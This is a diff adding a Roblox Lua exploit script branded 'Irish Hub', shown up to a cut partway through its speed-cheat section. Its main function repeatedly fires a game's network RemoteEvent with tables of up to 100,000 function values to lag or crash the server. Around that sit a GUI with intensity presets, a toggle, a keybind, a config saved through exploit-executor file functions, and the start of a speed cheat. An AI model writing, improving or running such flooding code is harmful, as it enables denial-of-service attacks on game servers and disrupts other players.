@@ -1,0 +1,984 @@
+local Players = game:GetService("Players")
+local UserInputService = game:GetService("UserInputService")
+local RunService = game:GetService("RunService")
+local HttpService = game:GetService("HttpService")
+local Stats = game:GetService("Stats")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local LocalPlayer = Players.LocalPlayer
+
+local PlayerGui = LocalPlayer:FindFirstChild("PlayerGui") or LocalPlayer:WaitForChild("PlayerGui", 15)
+if not PlayerGui then return end
+
+if _G.__IrishHubCleanup then
+    pcall(_G.__IrishHubCleanup)
+    _G.__IrishHubCleanup = nil
+end
+
+for _, v in ipairs(PlayerGui:GetChildren()) do
+    if v.Name == "IrishHub" then v:Destroy() end
+end
+
+local CONFIG = "packetlaggg.json"
+local BG_ID = "rbxassetid://78094456792780"
+local guiSize = 0.7
+local toggleState = false
+local keybind = nil
+local keybindInputType = nil
+local listeningForKey = false
+local laggerActive = false
+local laggerThread = nil
+local startTime = 0
+local currentTab = "PC"
+local dragging = false
+local dragStartPos = nil
+local dragStartKnob = nil
+local uiDragging = false
+local uiDragStart = nil
+local uiStartPos = nil
+local connections = {}
+local pingRunning = true
+local speedEnabled = false
+local speedStuds = 8
+local speedInterval = 0.1
+local customIntensity = 10000
+local PC_INTENSITY = 45000
+local MOBILE_INTENSITY = 18000
+
+local function track(conn)
+    table.insert(connections, conn)
+    return conn
+end
+
+local function corner(radius, parent)
+    local c = Instance.new("UICorner")
+    c.CornerRadius = UDim.new(0, radius)
+    c.Parent = parent
+    return c
+end
+
+local function stroke(color, thickness, transparency, parent)
+    local s = Instance.new("UIStroke")
+    s.Color = color
+    s.Thickness = thickness
+    s.Transparency = transparency
+    s.Parent = parent
+    return s
+end
+
+local function snapGui(value)
+    local steps = math.floor((value - 0.5) / 0.1 + 0.5)
+    return math.clamp(0.5 + steps * 0.1, 0.5, 1.5)
+end
+
+local function serializeKeybind()
+    if not keybind then return nil end
+    return { Name = keybind.Name, Type = keybindInputType }
+end
+
+local function saveData()
+    pcall(function()
+        writefile(CONFIG, HttpService:JSONEncode({
+            Tab = currentTab,
+            GuiSize = guiSize,
+            Toggle = toggleState,
+            Keybind = serializeKeybind(),
+            SpeedEnabled = speedEnabled,
+            SpeedStuds = speedStuds,
+            SpeedInterval = speedInterval,
+            CustomIntensity = customIntensity,
+        }))
+    end)
+end
+
+local function loadData()
+    if not isfile(CONFIG) then return end
+    local ok, raw = pcall(readfile, CONFIG)
+    if not ok or not raw or raw == "" then return end
+    local decoded, data = pcall(function() return HttpService:JSONDecode(raw) end)
+    if not decoded or type(data) ~= "table" then return end
+    if data.Tab == "PC" or data.Tab == "Mobile" or data.Tab == "Custom" then
+        currentTab = data.Tab
+    end
+    if data.GuiSize then guiSize = snapGui(tonumber(data.GuiSize) or 0.7) end
+    if data.Toggle ~= nil then toggleState = data.Toggle end
+    if data.Keybind then
+        local kb = data.Keybind
+        local name, itype
+        if type(kb) == "table" then
+            name = kb.Name
+            itype = kb.Type
+        elseif type(kb) == "string" then
+            name = kb
+            itype = "Keyboard"
+        end
+        if name then
+            local key = Enum.KeyCode[name]
+            if key then
+                keybind = key
+                keybindInputType = itype or "Keyboard"
+            end
+        end
+    end
+    if data.SpeedEnabled ~= nil then speedEnabled = data.SpeedEnabled end
+    if data.SpeedStuds then speedStuds = tonumber(data.SpeedStuds) or 8 end
+    if data.SpeedInterval then speedInterval = tonumber(data.SpeedInterval) or 0.1 end
+    if data.CustomIntensity then customIntensity = math.clamp(tonumber(data.CustomIntensity) or 10000, 1, 100000) end
+end
+
+loadData()
+
+local Event
+do
+    local ok, net = pcall(function()
+        local pkgs = ReplicatedStorage:WaitForChild("Packages", 5)
+        return pkgs and pkgs:WaitForChild("Net", 5)
+    end)
+    if ok and net then
+        Event = net:GetChildren()[6]
+    end
+end
+
+local function getIntensity()
+    if currentTab == "PC" then return PC_INTENSITY
+    elseif currentTab == "Mobile" then return MOBILE_INTENSITY
+    end
+    return customIntensity
+end
+
+local function startLagging()
+    if laggerActive then return end
+    laggerActive = true
+    startTime = os.clock()
+    if not Event then
+        local ok, net = pcall(function()
+            local pkgs = ReplicatedStorage:WaitForChild("Packages", 5)
+            return pkgs and pkgs:WaitForChild("Net", 5)
+        end)
+        if ok and net then Event = net:GetChildren()[6] end
+        if not Event then return end
+    end
+    local intensity = math.clamp(math.floor(tonumber(getIntensity()) or 10000), 1, 100000)
+    local payload = table.create(intensity, function() end)
+    laggerThread = task.spawn(function()
+        while laggerActive do
+            for _ = 1, 3 do
+                pcall(function() Event:FireServer(payload) end)
+            end
+            task.wait(0.01)
+        end
+    end)
+end
+
+local function stopLagging()
+    if not laggerActive then return end
+    laggerActive = false
+    if laggerThread then
+        pcall(task.cancel, laggerThread)
+        laggerThread = nil
+    end
+end
+
+for _, v in pairs(workspace:GetDescendants()) do
+    if v:IsA("Texture") or v:IsA("Decal") then
+        v:Destroy()
+    elseif v:IsA("Part") and v.Material ~= Enum.Material.Neon and v.Material ~= Enum.Material.ForceField then
+        v.Material = Enum.Material.SmoothPlastic
+    end
+end
+
+local ScreenGui = Instance.new("ScreenGui")
+ScreenGui.Name = "IrishHub"
+ScreenGui.ResetOnSpawn = false
+ScreenGui.IgnoreGuiInset = true
+ScreenGui.DisplayOrder = 999
+ScreenGui.Parent = PlayerGui
+
+local MainFrame = Instance.new("Frame")
+MainFrame.Name = "Main"
+MainFrame.AnchorPoint = Vector2.new(0.5, 0.5)
+MainFrame.Position = UDim2.new(0.5, 0, 0.5, 0)
+MainFrame.Size = UDim2.new(0, 300, 0, 400)
+MainFrame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+MainFrame.BorderSizePixel = 0
+MainFrame.Active = true
+MainFrame.Parent = ScreenGui
+corner(12, MainFrame)
+stroke(Color3.fromRGB(20, 110, 45), 1.5, 0.2, MainFrame)
+
+local GuiScale = Instance.new("UIScale")
+GuiScale.Scale = guiSize
+GuiScale.Parent = MainFrame
+
+local BGImage = Instance.new("ImageLabel")
+BGImage.Size = UDim2.new(1, 0, 1, 0)
+BGImage.BackgroundTransparency = 1
+BGImage.Image = BG_ID
+BGImage.ScaleType = Enum.ScaleType.Crop
+BGImage.ImageTransparency = 0.35
+BGImage.BorderSizePixel = 0
+BGImage.ZIndex = 1
+BGImage.Parent = MainFrame
+corner(12, BGImage)
+
+local HeaderFrame = Instance.new("Frame")
+HeaderFrame.Size = UDim2.new(1, -24, 0, 48)
+HeaderFrame.Position = UDim2.new(0, 12, 0, 12)
+HeaderFrame.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+HeaderFrame.BackgroundTransparency = 0.4
+HeaderFrame.BorderSizePixel = 0
+HeaderFrame.Active = true
+HeaderFrame.ZIndex = 2
+HeaderFrame.Parent = MainFrame
+corner(10, HeaderFrame)
+stroke(Color3.fromRGB(20, 110, 45), 1, 0.6, HeaderFrame)
+
+local AccentBar = Instance.new("Frame")
+AccentBar.Size = UDim2.new(0, 3, 0, 26)
+AccentBar.Position = UDim2.new(0, 10, 0, 11)
+AccentBar.BackgroundColor3 = Color3.fromRGB(30, 200, 80)
+AccentBar.BorderSizePixel = 0
+AccentBar.ZIndex = 3
+AccentBar.Parent = HeaderFrame
+corner(2, AccentBar)
+
+local TitleLabel = Instance.new("TextLabel")
+TitleLabel.Size = UDim2.new(0, 220, 0, 20)
+TitleLabel.Position = UDim2.new(0, 20, 0, 6)
+TitleLabel.BackgroundTransparency = 1
+TitleLabel.Text = "Irish Hub"
+TitleLabel.Font = Enum.Font.GothamBold
+TitleLabel.TextSize = 14
+TitleLabel.TextColor3 = Color3.fromRGB(30, 200, 80)
+TitleLabel.TextXAlignment = Enum.TextXAlignment.Left
+TitleLabel.ZIndex = 3
+TitleLabel.Parent = HeaderFrame
+
+local SubLabel = Instance.new("TextLabel")
+SubLabel.Size = UDim2.new(0, 200, 0, 12)
+SubLabel.Position = UDim2.new(0, 20, 0, 28)
+SubLabel.BackgroundTransparency = 1
+SubLabel.Text = "discord.gg/irsh"
+SubLabel.Font = Enum.Font.Gotham
+SubLabel.TextSize = 10
+SubLabel.TextColor3 = Color3.fromRGB(150, 150, 150)
+SubLabel.TextXAlignment = Enum.TextXAlignment.Left
+SubLabel.ZIndex = 3
+SubLabel.Parent = HeaderFrame
+
+local PingLabel = Instance.new("TextLabel")
+PingLabel.Size = UDim2.new(0, 60, 0, 12)
+PingLabel.Position = UDim2.new(1, -70, 0, 8)
+PingLabel.BackgroundTransparency = 1
+PingLabel.Text = "Ping: 0ms"
+PingLabel.Font = Enum.Font.GothamBold
+PingLabel.TextSize = 10
+PingLabel.TextColor3 = Color3.fromRGB(150, 150, 150)
+PingLabel.TextXAlignment = Enum.TextXAlignment.Right
+PingLabel.ZIndex = 3
+PingLabel.Parent = HeaderFrame
+
+local FpsLabel = Instance.new("TextLabel")
+FpsLabel.Size = UDim2.new(0, 60, 0, 12)
+FpsLabel.Position = UDim2.new(1, -70, 0, 24)
+FpsLabel.BackgroundTransparency = 1
+FpsLabel.Text = "FPS: 0"
+FpsLabel.Font = Enum.Font.GothamBold
+FpsLabel.TextSize = 10
+FpsLabel.TextColor3 = Color3.fromRGB(150, 150, 150)
+FpsLabel.TextXAlignment = Enum.TextXAlignment.Right
+FpsLabel.ZIndex = 3
+FpsLabel.Parent = HeaderFrame
+
+local ScaleBar = Instance.new("Frame")
+ScaleBar.Size = UDim2.new(0, 70, 0, 28)
+ScaleBar.Position = UDim2.new(0, 12, 0, 68)
+ScaleBar.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+ScaleBar.BackgroundTransparency = 0.4
+ScaleBar.BorderSizePixel = 0
+ScaleBar.ZIndex = 2
+ScaleBar.Parent = MainFrame
+corner(8, ScaleBar)
+stroke(Color3.fromRGB(20, 110, 45), 1, 0.6, ScaleBar)
+
+local SizeMinus = Instance.new("TextButton")
+SizeMinus.Size = UDim2.new(0, 22, 1, 0)
+SizeMinus.BackgroundTransparency = 1
+SizeMinus.Text = "-"
+SizeMinus.Font = Enum.Font.GothamBold
+SizeMinus.TextSize = 14
+SizeMinus.TextColor3 = Color3.fromRGB(240, 240, 240)
+SizeMinus.AutoButtonColor = false
+SizeMinus.Active = true
+SizeMinus.ZIndex = 3
+SizeMinus.Parent = ScaleBar
+
+local SizeLabel = Instance.new("TextLabel")
+SizeLabel.Size = UDim2.new(0, 26, 1, 0)
+SizeLabel.Position = UDim2.new(0, 22, 0, 0)
+SizeLabel.BackgroundTransparency = 1
+SizeLabel.Text = "70%"
+SizeLabel.Font = Enum.Font.GothamBold
+SizeLabel.TextSize = 10
+SizeLabel.TextColor3 = Color3.fromRGB(240, 240, 240)
+SizeLabel.TextXAlignment = Enum.TextXAlignment.Center
+SizeLabel.ZIndex = 3
+SizeLabel.Parent = ScaleBar
+
+local SizePlus = Instance.new("TextButton")
+SizePlus.Size = UDim2.new(0, 22, 1, 0)
+SizePlus.Position = UDim2.new(1, -22, 0, 0)
+SizePlus.BackgroundTransparency = 1
+SizePlus.Text = "+"
+SizePlus.Font = Enum.Font.GothamBold
+SizePlus.TextSize = 14
+SizePlus.TextColor3 = Color3.fromRGB(240, 240, 240)
+SizePlus.AutoButtonColor = false
+SizePlus.Active = true
+SizePlus.ZIndex = 3
+SizePlus.Parent = ScaleBar
+
+local function updateSizeLabel()
+    SizeLabel.Text = tostring(math.floor(guiSize * 100 + 0.5)) .. "%"
+end
+
+local function setGuiSize(value)
+    guiSize = snapGui(value)
+    GuiScale.Scale = guiSize
+    updateSizeLabel()
+    saveData()
+end
+
+track(SizeMinus.MouseButton1Click:Connect(function() setGuiSize(guiSize - 0.1) end))
+track(SizePlus.MouseButton1Click:Connect(function() setGuiSize(guiSize + 0.1) end))
+
+local TabRow = Instance.new("Frame")
+TabRow.Size = UDim2.new(1, -106, 0, 28)
+TabRow.Position = UDim2.new(0, 94, 0, 68)
+TabRow.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+TabRow.BackgroundTransparency = 0.4
+TabRow.BorderSizePixel = 0
+TabRow.Active = true
+TabRow.Interactable = true
+TabRow.ZIndex = 2
+TabRow.Parent = MainFrame
+corner(8, TabRow)
+stroke(Color3.fromRGB(20, 110, 45), 1, 0.6, TabRow)
+
+local PCTab = Instance.new("TextButton")
+PCTab.Size = UDim2.new(0.333, -2, 1, -6)
+PCTab.Position = UDim2.new(0, 3, 0, 3)
+PCTab.BackgroundColor3 = Color3.fromRGB(20, 110, 45)
+PCTab.BorderSizePixel = 0
+PCTab.AutoButtonColor = false
+PCTab.Active = true
+PCTab.Text = "PC"
+PCTab.Font = Enum.Font.GothamBold
+PCTab.TextSize = 11
+PCTab.TextColor3 = Color3.fromRGB(240, 240, 240)
+PCTab.ZIndex = 3
+PCTab.Parent = TabRow
+corner(6, PCTab)
+local PCStroke = stroke(Color3.fromRGB(30, 200, 80), 1.5, 0.1, PCTab)
+
+local MobileTab = Instance.new("TextButton")
+MobileTab.Size = UDim2.new(0.333, -2, 1, -6)
+MobileTab.Position = UDim2.new(0.333, 0, 0, 3)
+MobileTab.BackgroundColor3 = Color3.fromRGB(12, 12, 12)
+MobileTab.BorderSizePixel = 0
+MobileTab.AutoButtonColor = false
+MobileTab.Active = true
+MobileTab.Text = "MOBILE"
+MobileTab.Font = Enum.Font.GothamBold
+MobileTab.TextSize = 10
+MobileTab.TextColor3 = Color3.fromRGB(150, 150, 150)
+MobileTab.ZIndex = 3
+MobileTab.Parent = TabRow
+corner(6, MobileTab)
+local MobileStroke = stroke(Color3.fromRGB(20, 110, 45), 1, 0.6, MobileTab)
+
+local CustomTab = Instance.new("TextButton")
+CustomTab.Size = UDim2.new(0.334, -2, 1, -6)
+CustomTab.Position = UDim2.new(0.667, 0, 0, 3)
+CustomTab.BackgroundColor3 = Color3.fromRGB(12, 12, 12)
+CustomTab.BorderSizePixel = 0
+CustomTab.AutoButtonColor = false
+CustomTab.Active = true
+CustomTab.Text = "CUSTOM"
+CustomTab.Font = Enum.Font.GothamBold
+CustomTab.TextSize = 10
+CustomTab.TextColor3 = Color3.fromRGB(150, 150, 150)
+CustomTab.ZIndex = 3
+CustomTab.Parent = TabRow
+corner(6, CustomTab)
+local CustomStroke = stroke(Color3.fromRGB(20, 110, 45), 1, 0.6, CustomTab)
+
+local CustomIntensityPanel = Instance.new("Frame")
+CustomIntensityPanel.Size = UDim2.new(1, -24, 0, 36)
+CustomIntensityPanel.Position = UDim2.new(0, 12, 0, 318)
+CustomIntensityPanel.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+CustomIntensityPanel.BackgroundTransparency = 0.4
+CustomIntensityPanel.BorderSizePixel = 0
+CustomIntensityPanel.Visible = false
+CustomIntensityPanel.ZIndex = 2
+CustomIntensityPanel.Parent = MainFrame
+corner(8, CustomIntensityPanel)
+stroke(Color3.fromRGB(20, 110, 45), 1, 0.6, CustomIntensityPanel)
+
+local CustomIntensityLabel = Instance.new("TextLabel")
+CustomIntensityLabel.Size = UDim2.new(0, 90, 1, 0)
+CustomIntensityLabel.Position = UDim2.new(0, 12, 0, 0)
+CustomIntensityLabel.BackgroundTransparency = 1
+CustomIntensityLabel.Text = "Intensity"
+CustomIntensityLabel.Font = Enum.Font.GothamBold
+CustomIntensityLabel.TextSize = 12
+CustomIntensityLabel.TextColor3 = Color3.fromRGB(200, 200, 200)
+CustomIntensityLabel.TextXAlignment = Enum.TextXAlignment.Left
+CustomIntensityLabel.ZIndex = 3
+CustomIntensityLabel.Parent = CustomIntensityPanel
+
+local CustomIntensityBox = Instance.new("TextBox")
+CustomIntensityBox.Size = UDim2.new(0, 120, 0, 24)
+CustomIntensityBox.Position = UDim2.new(1, -132, 0.5, -12)
+CustomIntensityBox.BackgroundColor3 = Color3.fromRGB(12, 12, 12)
+CustomIntensityBox.BorderSizePixel = 0
+CustomIntensityBox.Text = tostring(customIntensity)
+CustomIntensityBox.Font = Enum.Font.GothamBold
+CustomIntensityBox.TextSize = 11
+CustomIntensityBox.TextColor3 = Color3.fromRGB(240, 240, 240)
+CustomIntensityBox.ClearTextOnFocus = false
+CustomIntensityBox.ZIndex = 3
+CustomIntensityBox.Parent = CustomIntensityPanel
+corner(5, CustomIntensityBox)
+stroke(Color3.fromRGB(20, 110, 45), 1, 0.4, CustomIntensityBox)
+
+track(CustomIntensityBox.FocusLost:Connect(function()
+    local n = tonumber(CustomIntensityBox.Text)
+    if n then customIntensity = math.clamp(math.floor(n), 1, 100000) end
+    CustomIntensityBox.Text = tostring(customIntensity)
+    saveData()
+end))
+
+local function refreshTabs()
+    local function setActive(btn, strokeObj, isActive)
+        if isActive then
+            btn.BackgroundColor3 = Color3.fromRGB(20, 110, 45)
+            btn.TextColor3 = Color3.fromRGB(240, 240, 240)
+            strokeObj.Color = Color3.fromRGB(30, 200, 80)
+            strokeObj.Transparency = 0.1
+        else
+            btn.BackgroundColor3 = Color3.fromRGB(12, 12, 12)
+            btn.TextColor3 = Color3.fromRGB(150, 150, 150)
+            strokeObj.Color = Color3.fromRGB(20, 110, 45)
+            strokeObj.Transparency = 0.6
+        end
+    end
+    setActive(PCTab, PCStroke, currentTab == "PC")
+    setActive(MobileTab, MobileStroke, currentTab == "Mobile")
+    setActive(CustomTab, CustomStroke, currentTab == "Custom")
+    CustomIntensityPanel.Visible = (currentTab == "Custom")
+end
+
+local function setTab(t)
+    if t ~= "PC" and t ~= "Mobile" and t ~= "Custom" then return end
+    currentTab = t
+    refreshTabs()
+    saveData()
+end
+
+track(PCTab.MouseButton1Click:Connect(function() setTab("PC") end))
+track(MobileTab.MouseButton1Click:Connect(function() setTab("Mobile") end))
+track(CustomTab.MouseButton1Click:Connect(function() setTab("Custom") end))
+
+local StatusRow = Instance.new("Frame")
+StatusRow.Size = UDim2.new(1, -24, 0, 38)
+StatusRow.Position = UDim2.new(0, 12, 0, 104)
+StatusRow.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+StatusRow.BackgroundTransparency = 0.4
+StatusRow.BorderSizePixel = 0
+StatusRow.ZIndex = 2
+StatusRow.Parent = MainFrame
+corner(8, StatusRow)
+stroke(Color3.fromRGB(20, 110, 45), 1, 0.6, StatusRow)
+
+local StatusDot = Instance.new("Frame")
+StatusDot.Size = UDim2.new(0, 10, 0, 10)
+StatusDot.Position = UDim2.new(0, 12, 0.5, -5)
+StatusDot.BackgroundColor3 = Color3.fromRGB(90, 90, 90)
+StatusDot.BorderSizePixel = 0
+StatusDot.ZIndex = 3
+StatusDot.Parent = StatusRow
+corner(5, StatusDot)
+
+local StatusLabel = Instance.new("TextLabel")
+StatusLabel.Size = UDim2.new(0, 100, 1, 0)
+StatusLabel.Position = UDim2.new(0, 28, 0, 0)
+StatusLabel.BackgroundTransparency = 1
+StatusLabel.Text = "IDLE"
+StatusLabel.Font = Enum.Font.GothamBold
+StatusLabel.TextSize = 12
+StatusLabel.TextColor3 = Color3.fromRGB(150, 150, 150)
+StatusLabel.TextXAlignment = Enum.TextXAlignment.Left
+StatusLabel.ZIndex = 3
+StatusLabel.Parent = StatusRow
+
+local TimerLabel = Instance.new("TextLabel")
+TimerLabel.Size = UDim2.new(0, 60, 1, 0)
+TimerLabel.Position = UDim2.new(1, -70, 0, 0)
+TimerLabel.BackgroundTransparency = 1
+TimerLabel.Text = "00:00"
+TimerLabel.Font = Enum.Font.GothamMedium
+TimerLabel.TextSize = 12
+TimerLabel.TextColor3 = Color3.fromRGB(150, 150, 150)
+TimerLabel.TextXAlignment = Enum.TextXAlignment.Right
+TimerLabel.ZIndex = 3
+TimerLabel.Parent = StatusRow
+
+local ToggleCard = Instance.new("Frame")
+ToggleCard.Size = UDim2.new(1, -24, 0, 44)
+ToggleCard.Position = UDim2.new(0, 12, 0, 150)
+ToggleCard.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+ToggleCard.BackgroundTransparency = 0.4
+ToggleCard.BorderSizePixel = 0
+ToggleCard.Active = true
+ToggleCard.ZIndex = 2
+ToggleCard.Parent = MainFrame
+corner(8, ToggleCard)
+stroke(Color3.fromRGB(20, 110, 45), 1, 0.6, ToggleCard)
+
+local KeybindBtn = Instance.new("TextButton")
+KeybindBtn.Size = UDim2.new(0, 70, 0, 26)
+KeybindBtn.Position = UDim2.new(0, 12, 0.5, -13)
+KeybindBtn.BackgroundColor3 = Color3.fromRGB(12, 12, 12)
+KeybindBtn.BorderSizePixel = 0
+KeybindBtn.AutoButtonColor = false
+KeybindBtn.Active = true
+KeybindBtn.Text = "?"
+KeybindBtn.Font = Enum.Font.GothamBold
+KeybindBtn.TextSize = 10
+KeybindBtn.TextColor3 = Color3.fromRGB(240, 240, 240)
+KeybindBtn.ZIndex = 3
+KeybindBtn.Parent = ToggleCard
+corner(6, KeybindBtn)
+local KeybindStroke = stroke(Color3.fromRGB(20, 110, 45), 1, 0.4, KeybindBtn)
+
+local TrackWidth = 56
+local TrackHeight = 26
+local KnobSize = 20
+local KnobPad = 3
+local KnobTravel = TrackWidth - KnobSize - (KnobPad * 2)
+
+local TrackFrame = Instance.new("Frame")
+TrackFrame.Size = UDim2.new(0, TrackWidth, 0, TrackHeight)
+TrackFrame.Position = UDim2.new(1, -TrackWidth - 14, 0.5, -TrackHeight / 2)
+TrackFrame.BackgroundColor3 = Color3.fromRGB(30, 30, 30)
+TrackFrame.BorderSizePixel = 0
+TrackFrame.ZIndex = 3
+TrackFrame.Parent = ToggleCard
+corner(TrackHeight / 2, TrackFrame)
+stroke(Color3.fromRGB(20, 110, 45), 1, 0.5, TrackFrame)
+
+local TrackFill = Instance.new("Frame")
+TrackFill.Size = UDim2.new(0, 0, 1, 0)
+TrackFill.BackgroundColor3 = Color3.fromRGB(20, 110, 45)
+TrackFill.BorderSizePixel = 0
+TrackFill.ZIndex = 4
+TrackFill.Parent = TrackFrame
+corner(TrackHeight / 2, TrackFill)
+
+local Knob = Instance.new("Frame")
+Knob.Size = UDim2.new(0, KnobSize, 0, KnobSize)
+Knob.Position = UDim2.new(0, KnobPad, 0.5, -KnobSize / 2)
+Knob.BackgroundColor3 = Color3.fromRGB(150, 150, 150)
+Knob.BorderSizePixel = 0
+Knob.ZIndex = 5
+Knob.Parent = TrackFrame
+corner(KnobSize / 2, Knob)
+local KnobStroke = stroke(Color3.fromRGB(20, 110, 45), 1, 0.5, Knob)
+
+local TrackHit = Instance.new("TextButton")
+TrackHit.Size = UDim2.new(1, 0, 1, 0)
+TrackHit.BackgroundTransparency = 1
+TrackHit.Text = ""
+TrackHit.AutoButtonColor = false
+TrackHit.Active = true
+TrackHit.ZIndex = 6
+TrackHit.Parent = TrackFrame
+
+local function visualOn()
+    TrackFrame.BackgroundColor3 = Color3.fromRGB(20, 110, 45)
+    TrackFill.BackgroundColor3 = Color3.fromRGB(30, 200, 80)
+    TrackFill:TweenSize(UDim2.new(1, 0, 1, 0), "Out", "Quad", 0.15, true)
+    Knob:TweenPosition(UDim2.new(0, KnobPad + KnobTravel, 0.5, -KnobSize / 2), "Out", "Quad", 0.15, true)
+    Knob.BackgroundColor3 = Color3.fromRGB(240, 240, 240)
+    KnobStroke.Color = Color3.fromRGB(30, 200, 80)
+end
+
+local function visualOff()
+    TrackFrame.BackgroundColor3 = Color3.fromRGB(30, 30, 30)
+    TrackFill.BackgroundColor3 = Color3.fromRGB(20, 110, 45)
+    TrackFill:TweenSize(UDim2.new(0, 0, 1, 0), "Out", "Quad", 0.15, true)
+    Knob:TweenPosition(UDim2.new(0, KnobPad, 0.5, -KnobSize / 2), "Out", "Quad", 0.15, true)
+    Knob.BackgroundColor3 = Color3.fromRGB(150, 150, 150)
+    KnobStroke.Color = Color3.fromRGB(20, 110, 45)
+end
+
+local function applyStatusVisual()
+    if laggerActive then
+        StatusDot.BackgroundColor3 = Color3.fromRGB(30, 200, 80)
+        StatusLabel.Text = "ACTIVE"
+        StatusLabel.TextColor3 = Color3.fromRGB(30, 200, 80)
+    else
+        StatusDot.BackgroundColor3 = Color3.fromRGB(90, 90, 90)
+        StatusLabel.Text = "IDLE"
+        StatusLabel.TextColor3 = Color3.fromRGB(150, 150, 150)
+    end
+end
+
+local function setToggle(state)
+    toggleState = state
+    if state then
+        visualOn()
+        startLagging()
+    else
+        visualOff()
+        stopLagging()
+    end
+    applyStatusVisual()
+    saveData()
+end
+
+track(TrackHit.MouseButton1Click:Connect(function() setToggle(not toggleState) end))
+
+track(TrackFrame.InputBegan:Connect(function(input)
+    if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+        dragging = true
+        dragStartPos = input.Position
+        dragStartKnob = Knob.Position
+    end
+end))
+
+track(UserInputService.InputChanged:Connect(function(input)
+    if dragging and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
+        local delta = (input.Position - dragStartPos).X
+        local newX = math.clamp(dragStartKnob.X.Offset + delta, KnobPad, KnobPad + KnobTravel)
+        Knob.Position = UDim2.new(0, newX, 0.5, -KnobSize / 2)
+    end
+end))
+
+track(UserInputService.InputEnded:Connect(function(input)
+    if dragging and (input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch) then
+        dragging = false
+        local currentX = Knob.Position.X.Offset
+        local mid = KnobPad + KnobTravel / 2
+        local target = currentX >= mid
+        setToggle(target)
+    end
+end))
+
+track(KeybindBtn.MouseButton1Click:Connect(function()
+    listeningForKey = true
+    KeybindBtn.Text = "..."
+    KeybindStroke.Color = Color3.fromRGB(30, 200, 80)
+end))
+
+track(UserInputService.InputBegan:Connect(function(input, processed)
+    if listeningForKey then
+        if input.UserInputType == Enum.UserInputType.Keyboard then
+            if input.KeyCode ~= Enum.KeyCode.Unknown then
+                keybind = input.KeyCode
+                keybindInputType = "Keyboard"
+                KeybindBtn.Text = input.KeyCode.Name
+                KeybindStroke.Color = Color3.fromRGB(20, 110, 45)
+                listeningForKey = false
+                saveData()
+            end
+        elseif input.UserInputType == Enum.UserInputType.Gamepad1 then
+            if input.KeyCode ~= Enum.KeyCode.Unknown then
+                keybind = input.KeyCode
+                keybindInputType = "Gamepad"
+                KeybindBtn.Text = input.KeyCode.Name
+                KeybindStroke.Color = Color3.fromRGB(20, 110, 45)
+                listeningForKey = false
+                saveData()
+            end
+        end
+        return
+    end
+    if processed then return end
+    if not keybind then return end
+    if input.KeyCode ~= keybind then return end
+    if keybindInputType == "Keyboard" and input.UserInputType ~= Enum.UserInputType.Keyboard then return end
+    if keybindInputType == "Gamepad" and input.UserInputType ~= Enum.UserInputType.Gamepad1 then return end
+    setToggle(not toggleState)
+end))
+
+local SectionLabel = Instance.new("TextLabel")
+SectionLabel.Size = UDim2.new(1, -24, 0, 16)
+SectionLabel.Position = UDim2.new(0, 12, 0, 202)
+SectionLabel.BackgroundTransparency = 1
+SectionLabel.Text = "SPEED"
+SectionLabel.Font = Enum.Font.GothamBold
+SectionLabel.TextSize = 11
+SectionLabel.TextColor3 = Color3.fromRGB(30, 200, 80)
+SectionLabel.TextXAlignment = Enum.TextXAlignment.Left
+SectionLabel.ZIndex = 3
+SectionLabel.Parent = MainFrame
+
+local SpeedCard = Instance.new("Frame")
+SpeedCard.Size = UDim2.new(1, -24, 0, 44)
+SpeedCard.Position = UDim2.new(0, 12, 0, 220)
+SpeedCard.BackgroundColor3 = Color3.fromRGB(0, 0, 0)
+SpeedCard.BackgroundTransparency = 0.4
+SpeedCard.BorderSizePixel = 0
+SpeedCard.Active = true
+SpeedCard.ZIndex = 2
+SpeedCard.Parent = MainFrame
+corner(8, SpeedCard)
+stroke(Color3.fromRGB(20, 110, 45), 1, 0.6, SpeedCard)
+
+local SpeedLabel = Instance.new("TextLabel")
+SpeedLabel.Size = UDim2.new(0, 80, 1, 0)
+SpeedLabel.Position = UDim2.new(0, 12, 0, 0)
+SpeedLabel.BackgroundTransparency = 1
+SpeedLabel.Text = "Speed"
+SpeedLabel.Font = Enum.Font.GothamBold
+SpeedLabel.TextSize = 12
+SpeedLabel.TextColor3 = Color3.fromRGB(240, 240, 240)
+SpeedLabel.TextXAlignment = Enum.TextXAlignment.Left
+SpeedLabel.ZIndex = 3
+SpeedLabel.Parent = SpeedCard
+
+local SpeedTrack = Instance.new("Frame")
+SpeedTrack.Size = UDim2.new(0, TrackWidth, 0, TrackHeight)
+SpeedTrack.Position = UDim2.new(1, -TrackWidth - 14, 0.5, -TrackHeight / 2)
+SpeedTrack.BackgroundColor3 = Color3.fromRGB(30, 30, 30)
+SpeedTrack.BorderSizePixel = 0
+SpeedTrack.ZIndex = 3
+SpeedTrack.Parent = SpeedCard
+corner(TrackHeight / 2, SpeedTrack)
+stroke(Color3.fromRGB(20, 110, 45), 1, 0.5, SpeedTrack)
+
+local SpeedFill = Instance.new("Frame")
+SpeedFill.Size = UDim2.new(0, 0, 1, 0)
+SpeedFill.BackgroundColor3 = Color3.fromRGB(20, 110, 45)
+SpeedFill.BorderSizePixel = 0
+SpeedFill.ZIndex = 4
+SpeedFill.Parent = SpeedTrack
+corner(TrackHeight / 2, SpeedFill)
+
+local SpeedKnob = Instance.new("Frame")
+SpeedKnob.Size = UDim2.new(0, KnobSize, 0, KnobSize)
+SpeedKnob.Position = UDim2.new(0, KnobPad, 0.5, -KnobSize / 2)
+SpeedKnob.BackgroundColor3 = Color3.fromRGB(150, 150, 150)
+SpeedKnob.BorderSizePixel = 0
+SpeedKnob.ZIndex = 5
+SpeedKnob.Parent = SpeedTrack
+corner(KnobSize / 2, SpeedKnob)
+local SpeedKnobStroke = stroke(Color3.fromRGB(20, 110, 45), 1, 0.5, SpeedKnob)
+
+local SpeedHit = Instance.new("TextButton")
+SpeedHit.Size = UDim2.new(1, 0, 1, 0)
+SpeedHit.BackgroundTransparency = 1
+SpeedHit.Text = ""
